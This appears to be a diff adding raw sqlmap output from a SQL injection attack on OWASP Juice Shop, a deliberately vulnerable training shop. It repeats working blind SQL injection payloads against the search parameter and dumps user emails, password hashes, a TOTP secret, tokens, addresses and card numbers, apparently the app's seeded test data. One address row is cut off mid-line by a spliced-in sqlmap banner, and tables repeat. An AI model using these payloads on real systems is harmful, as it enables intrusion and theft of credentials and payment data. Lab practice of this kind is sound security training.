+| 5  | 5      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 6  | 6      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 7  | 7      | 100     | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 8  | 8      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 9  | 9      | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 10 | 10     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 11 | 11     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 12 | 12     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 13 | 13     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 14 | 14     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 15 | 15     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 16 | 16     | 100     | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 17 | 17     | 200     | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 18 | 18     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 19 | 19     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 20 | 20     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 21 | 21     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
+| 22 | 22     | 0       | 2026-11-08 21:54:26.260 +00:00 | 2026-11-08 21:54:26.260 +00:00 |
++----+--------+---------+--------------------------------+--------------------------------+
+
+Database: <current>
+Table: Addresses
+[6 entries]
++----+--------+--------------+--------------------+------------------------------+---------+------------------+--------------------------------+------------+--------------------------------+--------------------+
+| id | UserId | city         | state              | country                      | zipCode | fullName         | createdAt                      | mobileNum  | updatedAt                      | streetAddress      |
++----+--------+--------------+--------------------+------------------------------+---------+------------------+--------------------------------+------------+--------------------------------+--------------------+
+| 1  | 4      | Uetersen     | Schleswig-Holstein | Germany                      | 25436   | Bjoern Kimminich | 2026-11-08 21:54:23.984 +00:00 | 4917000001 | 2026-11-08 21:54:23.984 +00:00 | Am Lokalhorst 42   |
+| 2  | 17     | Mocktown     | Testilvania        | United Fakedom               | 12345   | Tim Tester       | 2026-11-08 21:54:24.081 +00:00 | 4917000000 | 2026-11-08 21:54:24.081 +00:00 | Dummystreet 42     |
+| 3  | 1      | Test         | Test               | Test                         | 4711    | Administrator    | 2026-11-08 21:54:24.089 +00:00 | 1234567890 | 2026-11-08 21:54:24.089 +00:00 | 0815 Test Street   |
+| 4  | 2      | Deck 5       | USS Enterprise     | Space                        | 1701    | Jim              | 2026-11-08 21:54:24.092 +00:00 | 523423432  | 2026-11-08 21:54:24.092 +00:00 | Room 3F 121        |
+| 5  | 2      | Deneva       | Beta Darius System | United Federation of Planets | GSK783  | Sam              sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+Database: <current>
+Table: Users
+[22 entries]
++----+------------+----------------------------+----------+----------------------------------+------------+--------------------------------+--------------------------------+--------------------------------+----------------------------------+------------------------------------------------------------------+-------------+-----------------------------------------------+
+| id | role       | email                      | isActive | password                         | username   | createdAt                      | deletedAt                      | updatedAt                      | totpSecret                       | deluxeToken                                                      | lastLoginIp | profileImage                                  |
++----+------------+----------------------------+----------+----------------------------------+------------+--------------------------------+--------------------------------+--------------------------------+----------------------------------+------------------------------------------------------------------+-------------+-----------------------------------------------+
+| 9  | admin      | J12934@juice-sh.op         | 1        | 0192023a7bbd73250516f069df18b500 | <blank>    | 2026-11-08 21:54:23.959 +00:00 | NULL                           | 2026-11-08 21:54:23.959 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 15 | customer   | accountant@juice-sh.op     | 1        | e541ca7ecf72b8d1286474fc613e5e45 | <blank>    | 2026-11-08 21:54:23.959 +00:00 | NULL                           | 2026-11-08 21:54:23.959 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 1  | customer   | admin@juice-sh.op          | 1        | 0c36e517e3fa95aabf1bbffc6744a4ef | <blank>    | 2026-11-08 21:54:23.959 +00:00 | NULL                           | 2026-11-08 21:54:23.959 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 11 | admin      | amy@juice-sh.op            | 1        | 6edd9d726cbdc873c539e41ae8757b8c | bkimminich | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 3  | deluxe     | bender@juice-sh.op         | 1        | 861917d5fa5f1172f931dc700d81a8fb | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | d715c2c75d4a42d3825a050e0a0163c1959b51165373f17bd8eed7b1e05bf20d | <blank>     | assets/public/images/uploads/default.svg      |
+| 4  | admin      | bjoern.kimminich@gmail.com | 1        | 3869433d74e3d0c86fd25562f836bc82 | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 12 | customer   | bjoern@juice-sh.op         | 1        | f2f933d0bb0ba057bc8e33b8ebd6d9e8 | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 13 | customer   | bjoern@owasp.org           | 1        | b03f4b0ba8b458fa0acdc02cdb953bc8 | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 14 | admin      | chris.pike@juice-sh.op     | 1        | 3c2abc04e4a6ea8f1327d0aae3714b7d | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 5  | admin      | ciso@juice-sh.op           | 1        | 9ad5b0492bbe528583e128d2a8941de4 | wurstbrot  | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | IFTXE3SPOEYVURT2MRYGI52TKJ4HC3KH | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 17 | customer   | demo                       | 1        | 030f05e45e30710c3ad3c32f00de0473 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 19 | admin      | emma@juice-sh.op           | 1        | 7f311911af16fa8f418dd1a3051d6810 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/12.png           |
+| 21 | deluxe     | ethereum@juice-sh.op       | 1        | 9283f1b2e9669749081963be0462e466 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | efe2f1599e2d93440d5243a1ffaf5a413b70cf3ac97156bd6fab9b5ddfcbe0e4 | <blank>     | assets/public/images/uploads/13.jpg           |
+| 2  | customer   | jim@juice-sh.op            | 1        | 10a783b9ed19ea1c67c3a27699f0095b | <blank>    | 2026-11-08 21:54:23.961 +00:00 | 2026-11-08 21:54:24.071 +00:00 | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 18 | accounting | john@juice-sh.op           | 1        | 963e10f92a70b4b463220cb4c5d636dc | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | 123.456.789 | assets/public/images/uploads/default.svg      |
+| 8  | customer   | mc.safesearch@juice-sh.op  | 1        | 05f92148b4b60f7dacd04cceebb8f1af | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 7  | customer   | morty@juice-sh.op          | 1        | fe01ce2a7fbac8fafaed7c982a04e229 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 20 | customer   | stan@juice-sh.op           | 1        | 00479e957b6b42c459ee5746478e4d45 | j0hNny     | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 6  | customer   | support@juice-sh.op        | 1        | 402f1c4a75e316afec5a6ea63147f739 | E=ma²      | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 22 | deluxe     | testing@juice-sh.op        | 1        | e9048a3f43dd5e094ef733f3bd88ea64 | SmilinStan | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | 8f70e0f4b05685efff1ab979e8f5d7e39850369309bb206c2ad3f7d51a1f4e39 | <blank>     | assets/public/images/uploads/20.jpg           |
+| 16 | deluxe     | uvogin@juice-sh.op         | 1        | 2c17c6393771ee3048ae34d6b380c5ec | evmrox     | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | b49b30b294d8c76f5a34fc243b9b9cccb057b3f675b07a5782276a547957f8ff | <blank>     | assets/public/images/uploads/default.svg      |
+| 10 | admin      | wurstbrot@juice-sh.op      | 1        | b616a64605a07941fbd31868aea3b54b | <blank>    | 2026-11-08 21:54:23.962 +00:00 | NULL                           | 2026-11-08 21:54:23.962 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
++----+------------+----------------------------+----------+----------------------------------+------------+--------------------------------+--------------------------------+--------------------------------+----------------------------------+------------------------------------------------------------------+-------------+-----------------------------------------------+
+
+Database: <current>
+Table: Baskets
+[5 entries]
++----+--------+--------+--------------------------------+--------------------------------+
+| id | UserId | coupon | createdAt                      | updatedAt                      |
++----+--------+--------+--------------------------------+--------------------------------+
+| 1  | 1      | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 2  | 2      | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 3  | 3      | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 4  | 11     | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
+| 5  | 16     | NULL   | 2026-11-08 21:54:26.033 +00:00 | 2026-11-08 21:54:26.033 +00:00 |
++----+--------+--------+--------------------------------+--------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+Database: <current>
+Table: Users
+[22 entries]
++----+------------+----------------------------+----------+----------------------------------+------------+--------------------------------+--------------------------------+--------------------------------+----------------------------------+------------------------------------------------------------------+-------------+-----------------------------------------------+
+| id | role       | email                      | isActive | password                         | username   | createdAt                      | deletedAt                      | updatedAt                      | totpSecret                       | deluxeToken                                                      | lastLoginIp | profileImage                                  |
++----+------------+----------------------------+----------+----------------------------------+------------+--------------------------------+--------------------------------+--------------------------------+----------------------------------+------------------------------------------------------------------+-------------+-----------------------------------------------+
+| 9  | admin      | J12934@juice-sh.op         | 1        | 0192023a7bbd73250516f069df18b500 | <blank>    | 2026-11-08 21:54:23.959 +00:00 | NULL                           | 2026-11-08 21:54:23.959 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 15 | customer   | accountant@juice-sh.op     | 1        | e541ca7ecf72b8d1286474fc613e5e45 | <blank>    | 2026-11-08 21:54:23.959 +00:00 | NULL                           | 2026-11-08 21:54:23.959 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 1  | customer   | admin@juice-sh.op          | 1        | 0c36e517e3fa95aabf1bbffc6744a4ef | <blank>    | 2026-11-08 21:54:23.959 +00:00 | NULL                           | 2026-11-08 21:54:23.959 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 11 | admin      | amy@juice-sh.op            | 1        | 6edd9d726cbdc873c539e41ae8757b8c | bkimminich | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 3  | deluxe     | bender@juice-sh.op         | 1        | 861917d5fa5f1172f931dc700d81a8fb | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | d715c2c75d4a42d3825a050e0a0163c1959b51165373f17bd8eed7b1e05bf20d | <blank>     | assets/public/images/uploads/default.svg      |
+| 4  | admin      | bjoern.kimminich@gmail.com | 1        | 3869433d74e3d0c86fd25562f836bc82 | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 12 | customer   | bjoern@juice-sh.op         | 1        | f2f933d0bb0ba057bc8e33b8ebd6d9e8 | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 13 | customer   | bjoern@owasp.org           | 1        | b03f4b0ba8b458fa0acdc02cdb953bc8 | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 14 | admin      | chris.pike@juice-sh.op     | 1        | 3c2abc04e4a6ea8f1327d0aae3714b7d | <blank>    | 2026-11-08 21:54:23.960 +00:00 | NULL                           | 2026-11-08 21:54:23.960 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 5  | admin      | ciso@juice-sh.op           | 1        | 9ad5b0492bbe528583e128d2a8941de4 | wurstbrot  | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | IFTXE3SPOEYVURT2MRYGI52TKJ4HC3KH | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
+| 17 | customer   | demo                       | 1        | 030f05e45e30710c3ad3c32f00de0473 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 19 | admin      | emma@juice-sh.op           | 1        | 7f311911af16fa8f418dd1a3051d6810 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/12.png           |
+| 21 | deluxe     | ethereum@juice-sh.op       | 1        | 9283f1b2e9669749081963be0462e466 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | efe2f1599e2d93440d5243a1ffaf5a413b70cf3ac97156bd6fab9b5ddfcbe0e4 | <blank>     | assets/public/images/uploads/13.jpg           |
+| 2  | customer   | jim@juice-sh.op            | 1        | 10a783b9ed19ea1c67c3a27699f0095b | <blank>    | 2026-11-08 21:54:23.961 +00:00 | 2026-11-08 21:54:24.071 +00:00 | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 18 | accounting | john@juice-sh.op           | 1        | 963e10f92a70b4b463220cb4c5d636dc | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | 123.456.789 | assets/public/images/uploads/default.svg      |
+| 8  | customer   | mc.safesearch@juice-sh.op  | 1        | 05f92148b4b60f7dacd04cceebb8f1af | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 7  | customer   | morty@juice-sh.op          | 1        | fe01ce2a7fbac8fafaed7c982a04e229 | <blank>    | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 20 | customer   | stan@juice-sh.op           | 1        | 00479e957b6b42c459ee5746478e4d45 | j0hNny     | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 6  | customer   | support@juice-sh.op        | 1        | 402f1c4a75e316afec5a6ea63147f739 | E=ma²      | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/default.svg      |
+| 22 | deluxe     | testing@juice-sh.op        | 1        | e9048a3f43dd5e094ef733f3bd88ea64 | SmilinStan | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | 8f70e0f4b05685efff1ab979e8f5d7e39850369309bb206c2ad3f7d51a1f4e39 | <blank>     | assets/public/images/uploads/20.jpg           |
+| 16 | deluxe     | uvogin@juice-sh.op         | 1        | 2c17c6393771ee3048ae34d6b380c5ec | evmrox     | 2026-11-08 21:54:23.961 +00:00 | NULL                           | 2026-11-08 21:54:23.961 +00:00 | <blank>                          | b49b30b294d8c76f5a34fc243b9b9cccb057b3f675b07a5782276a547957f8ff | <blank>     | assets/public/images/uploads/default.svg      |
+| 10 | admin      | wurstbrot@juice-sh.op      | 1        | b616a64605a07941fbd31868aea3b54b | <blank>    | 2026-11-08 21:54:23.962 +00:00 | NULL                           | 2026-11-08 21:54:23.962 +00:00 | <blank>                          | <blank>                                                          | <blank>     | assets/public/images/uploads/defaultAdmin.png |
++----+------------+----------------------------+----------+----------------------------------+------------+--------------------------------+--------------------------------+--------------------------------+----------------------------------+------------------------------------------------------------------+-------------+-----------------------------------------------+
+
+Database: <current>
+Table: Memories
+[10 entries]
++----+--------+------------------------------------------------------+--------------------------------+-----------------------------------------------------------------------------------------------------+--------------------------------+
+| id | UserId | caption                                              | createdAt                      | imagePath                                                                                           | updatedAt                      |
++----+--------+------------------------------------------------------+--------------------------------+-----------------------------------------------------------------------------------------------------+--------------------------------+
+| 1  | 13     | 😼 #zatschi #whoneedsfourlegs                        | 2026-11-08 21:54:26.330 +00:00 | assets/public/images/uploads/ᓚᘏᗢ-#zatschi-#whoneedsfourlegs-1572600969477.jpg                       | 2026-11-08 21:54:26.330 +00:00 |
+| 2  | 4      | Magn(et)ificent!                                     | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/magn(et)ificent!-1571814229653.jpg                                     | 2026-11-08 21:54:26.331 +00:00 |
+| 3  | 4      | My rare collectors item! [̲̅$̲̅(̲̅ ͡° ͜ʖ ͡°̲̅)̲̅$̲̅] | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/my-rare-collectors-item!-[̲̅$̲̅(̲̅-͡°-͜ʖ-͡°̲̅)̲̅$̲̅]-1572603645543.jpg | 2026-11-08 21:54:26.331 +00:00 |
+| 4  | 21     | Welcome to the Bee Haven (/#/bee-haven)🐝            | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/BeeHaven.png                                                           | 2026-11-08 21:54:26.331 +00:00 |
+| 5  | 13     | Sorted the pieces, starting assembly process...      | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/sorted-the-pieces,-starting-assembly-process-1721152307290.jpg         | 2026-11-08 21:54:26.331 +00:00 |
+| 6  | 13     | Building something literally bottom up...            | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/building-something-literally-bottom-up-1721152342603.jpg               | 2026-11-08 21:54:26.331 +00:00 |
+| 7  | 13     | Putting in the hardware...                           | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/putting-in-the-hardware-1721152366854.jpg                              | 2026-11-08 21:54:26.331 +00:00 |
+| 8  | 13     | Everything up and running!                           | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/everything-up-and-running!-1721152385146.jpg                           | 2026-11-08 21:54:26.331 +00:00 |
+| 9  | 18     | I love going hiking here...                          | 2026-11-08 21:54:26.342 +00:00 | assets/public/images/uploads/favorite-hiking-place.png                                              | 2026-11-08 21:54:26.342 +00:00 |
+| 10 | 19     | My old workplace...                                  | 2026-11-08 21:54:26.345 +00:00 | assets/public/images/uploads/IMG_4253.jpg                                                           | 2026-11-08 21:54:26.345 +00:00 |
++----+--------+------------------------------------------------------+--------------------------------+-----------------------------------------------------------------------------------------------------+--------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=test%' AND 8310=8310 AND 'QbTW%'='QbTW
+
+    Type: time-based blind
+    Title: SQLite > 2.0 AND time-based blind (heavy query)
+    Payload: q=test%' AND 4821=LIKE(CHAR(65,66,67,68,69,70,71),UPPER(HEX(RANDOMBLOB(500000000/2)))) AND 'OlNa%'='OlNa
+---
+back-end DBMS: SQLite
+Database: <current>
+Table: Recycles
+[9 entries]
++----+--------+-----------+--------------------------------+----------+----------+--------------------------------+--------------------------------+
+| id | UserId | AddressId | date                           | isPickup | quantity | createdAt                      | updatedAt                      |
++----+--------+-----------+--------------------------------+----------+----------+--------------------------------+--------------------------------+
+| 1  | 2      | 4         | 2270-01-17 00:00:00.000 +00:00 | 1        | 800      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 2  | 3      | 6         | 2006-01-14 00:00:00.000 +00:00 | 1        | 1320     | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 3  | 4      | 1         | 2018-04-16 00:00:00.000 +00:00 | 1        | 120      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 4  | 1      | 3         | 2018-01-17 00:00:00.000 +00:00 | 1        | 300      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 5  | 4      | 1         | 2018-03-17 00:00:00.000 +00:00 | 1        | 350      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 6  | 3      | 6         | 2018-07-17 00:00:00.000 +00:00 | 1        | 200      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 7  | 4      | 1         | 2018-03-19 00:00:00.000 +00:00 | 1        | 140      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 8  | 1      | 3         | 2018-05-12 00:00:00.000 +00:00 | 1        | 150      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
+| 9  | 16     | 2         | 2019-02-18 00:00:00.000 +00:00 | 1        | 500      | 2026-11-08 21:54:26.111 +00:00 | 2026-11-08 21:54:26.111 +00:00 |
++----+--------+-----------+--------------------------------+----------+----------+--------------------------------+--------------------------------+
+
+Database: <current>
+Table: Cards
+[6 entries]
++----+--------+------------------+---------+----------+------------------+--------------------------------+--------------------------------+
+| id | UserId | cardNum          | expYear | expMonth | fullName         | createdAt                      | updatedAt                      |
++----+--------+------------------+---------+----------+------------------+--------------------------------+--------------------------------+
+| 1  | 4      | 4815205605542754 | 2092    | 12       | Bjoern Kimminich | 2026-11-08 21:54:24.046 +00:00 | 2026-11-08 21:54:24.046 +00:00 |
+| 2  | 17     | 1234567812345678 | 2099    | 12       | Tim Tester       | 2026-11-08 21:54:24.104 +00:00 | 2026-11-08 21:54:24.104 +00:00 |
+| 3  | 1      | 4716190207394368 | 2081    | 2        | Administrator    | 2026-11-08 21:54:24.110 +00:00 | 2026-11-08 21:54:24.110 +00:00 |
+| 4  | 1      | 4024007105648108 | 2086    | 4        | Administrator    | 2026-11-08 21:54:24.110 +00:00 | 2026-11-08 21:54:24.110 +00:00 |
+| 5  | 2      | 5107891722278705 | 2099    | 11       | Jim              | 2026-11-08 21:54:24.118 +00:00 | 2026-11-08 21:54:24.118 +00:00 |
+| 6  | 3      | 4716943969046208 | 2081    | 2        | Bender           | 2026-11-08 21:54:24.122 +00:00 | 2026-11-08 21:54:24.122 +00:00 |
++----+--------+------------------+---------+----------+------------------+--------------------------------+--------------------------------+
+
+Database: <current>
+Table: Memories
+[10 entries]
++----+--------+------------------------------------------------------+--------------------------------+-----------------------------------------------------------------------------------------------------+--------------------------------+
+| id | UserId | caption                                              | createdAt                      | imagePath                                                                                           | updatedAt                      |
++----+--------+------------------------------------------------------+--------------------------------+-----------------------------------------------------------------------------------------------------+--------------------------------+
+| 1  | 13     | 😼 #zatschi #whoneedsfourlegs                        | 2026-11-08 21:54:26.330 +00:00 | assets/public/images/uploads/ᓚᘏᗢ-#zatschi-#whoneedsfourlegs-1572600969477.jpg                       | 2026-11-08 21:54:26.330 +00:00 |
+| 2  | 4      | Magn(et)ificent!                                     | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/magn(et)ificent!-1571814229653.jpg                                     | 2026-11-08 21:54:26.331 +00:00 |
+| 3  | 4      | My rare collectors item! [̲̅$̲̅(̲̅ ͡° ͜ʖ ͡°̲̅)̲̅$̲̅] | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/my-rare-collectors-item!-[̲̅$̲̅(̲̅-͡°-͜ʖ-͡°̲̅)̲̅$̲̅]-1572603645543.jpg | 2026-11-08 21:54:26.331 +00:00 |
+| 4  | 21     | Welcome to the Bee Haven (/#/bee-haven)🐝            | 2026-11-08 21:54:26.331 +00:00 | assets/public/images/uploads/BeeHaven.png                                                           | 2026-11-08 21:54:26.331 +00:00 |
